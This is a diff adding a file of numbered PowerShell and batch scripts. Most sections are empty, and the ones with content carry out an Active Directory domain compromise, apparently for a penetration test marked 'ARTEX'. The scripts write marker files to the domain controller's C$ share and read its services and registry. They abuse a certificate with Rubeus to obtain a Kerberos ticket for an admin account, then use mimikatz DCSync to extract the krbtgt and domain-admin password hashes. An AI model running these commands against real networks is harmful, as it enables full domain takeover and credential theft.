@@ -1,0 +1,86 @@
+
+########################################################################
+### script14.ps1
+########################################################################
+@echo off
+(
+echo === whoami ===
+whoami
+echo === open C$ ===
+dir \\dc01\C$ | findstr /i "Windows Users Program"
+echo === write marker to dc01 C$ ===
+echo DA-PTH-OK %DATE% %TIME% > \\dc01\C$\Windows\Temp\artex_da_marker.txt
+echo write_rc=%errorlevel%
+type \\dc01\C$\Windows\Temp\artex_da_marker.txt
+echo === SCM query on dc01 ===
+sc \\dc01 query type= service state= active | findstr /i "SERVICE_NAME"
+echo === read DC registry ===
+reg query \\dc01\HKLM\SYSTEM\CurrentControlSet\Control\ComputerName\ComputerName /v ComputerName
+) > C:\Temp\pth_out.txt 2>&1
+
+------------------------------------------------------------
+
+########################################################################
+### script19.ps1
+########################################################################
+
+########################################################################
+### script22.ps1
+########################################################################
+$ErrorActionPreference='Continue'
+"=== CERT DETAIL"; & certutil -dump C:\Temp\ad.pem 2>&1 | Select-String -Pattern 'Subject|UPN|Principal|Template|NotAfter|Alternative|adm.r.cruz|EKU|Key Usages' | % { $_.Line }
+"=== MERGEPFX"; & certutil -MergePFX C:\Temp\ad.pem C:\Temp\ad.pfx Pfx123! 2>&1 | Out-String
+if(Test-Path C:\Temp\ad.pfx){ "PFX_OK " + (Get-Item C:\Temp\ad.pfx).Length } else { 'NO_PFX' }
+"=== ASKTGT"; & C:\Temp\Rubeus.exe asktgt /user:adm.r.cruz /certificate:C:\Temp\ad.pfx /password:Pfx123! /domain:corp.mizanchain.com /dc:10.10.1.10 /ptt /nowrap 2>&1 | Out-String
+"=== KLIST"; klist 2>&1 | Out-String
+"=== MARKER"; try{ "ARTEX-ESC1-DA " + (Get-Date -Format o) + " host=" + $env:COMPUTERNAME | Out-File -Encoding ascii \\dc01\C$\Windows\Temp\artex_esc1_marker.txt; "WROTE"; Get-Content \\dc01\C$\Windows\Temp\artex_esc1_marker.txt }catch{ "WRITE_FAIL " + $_.Exception.Message }
+"=== DIR"; dir \\dc01\C$ 2>&1 | Select-Object -First 6 | Out-String
+
+------------------------------------------------------------
+
+########################################################################
+### script23.ps1
+########################################################################
+$ErrorActionPreference='Continue'
+"=== SAN"; & certutil -dump C:\Temp\ad.pem 2>&1 | Select-String -Pattern 'Subject:|UPN|Template|NotAfter|adm\.r\.cruz|Key Usages' | % { $_.Line }
+"=== PURGE"; klist purge 2>&1 | Out-String
+"=== ASKTGT"
+& C:\Temp\Rubeus.exe asktgt /user:adm.r.cruz /certificate:C:\Temp\ad.pfx /password:Pfx123! /domain:corp.mizanchain.com /dc:10.10.1.10 /outfile:C:\Temp\ad.kirbi /ptt /nowrap 2>&1 | Select-String -Pattern 'Action|Base64|LUID|ServiceName|UserName|EndTime|RenewTime|Ticket|STATUS|error|\[!\]' | % { $_.Line }
+"=== KLIST_ADM"; klist 2>&1 | Select-String -Pattern 'adm\.r\.cruz|krbtgt' | % { $_.Line }
+"=== SVC_TGS"; & C:\Temp\Rubeus.exe klist /service:cifs/dc01.corp.mizanchain.com 2>&1 | Select-String -Pattern 'Client|Server|Ticket|adm\.r\.cruz' | % { $_.Line }
+"=== MARKER"
+Remove-Item \\dc01\C$\Windows\Temp\artex_esc1_marker.txt -ErrorAction SilentlyContinue
+"ARTEX-ESC1-PKINIT " + (Get-Date -Format o) + " host=" + $env:COMPUTERNAME | Out-File -Encoding ascii \\dc01\C$\Windows\Temp\artex_esc1_marker.txt
+"mk_rc=$LASTEXITCODE"; Get-Content \\dc01\C$\Windows\Temp\artex_esc1_marker.txt
+"=== DCSYNC_KRBTGT"
+& C:\Temp\mk.exe "privilege::debug" "lsadump::dcsync /domain:corp.mizanchain.com /dc:dc01.corp.mizanchain.com /user:krbtgt /authticket:C:\Temp\ad.kirbi" "exit" 2>&1 | Select-String -Pattern 'SAM Username|Object RID|Object Security|NTLM|SHA1|aes256_hmac|Credentials|Kerberos|error|Using' | % { $_.Line }
+"=== DCSYNC_DA"
+& C:\Temp\mk.exe "privilege::debug" "lsadump::dcsync /domain:corp.mizanchain.com /dc:dc01.corp.mizanchain.com /user:adm.r.cruz /authticket:C:\Temp\ad.kirbi" "exit" 2>&1 | Select-String -Pattern 'SAM Username|Object RID|NTLM|SHA1|aes256_hmac' | % { $_.Line }
+"=== PEMB64"
+[Convert]::ToBase64String([IO.File]::ReadAllBytes('C:\Temp\ad.pem'))
+
+------------------------------------------------------------
+
+########################################################################
+### script93.ps1
+########################################################################
+
+########################################################################
+### script94.ps1
+########################################################################
+
+########################################################################
+### script95.ps1
+########################################################################
+
+########################################################################
+### script96.ps1
+########################################################################
+
+########################################################################
+### script98.ps1
+########################################################################
+
+########################################################################
+### script99.ps1
+########################################################################
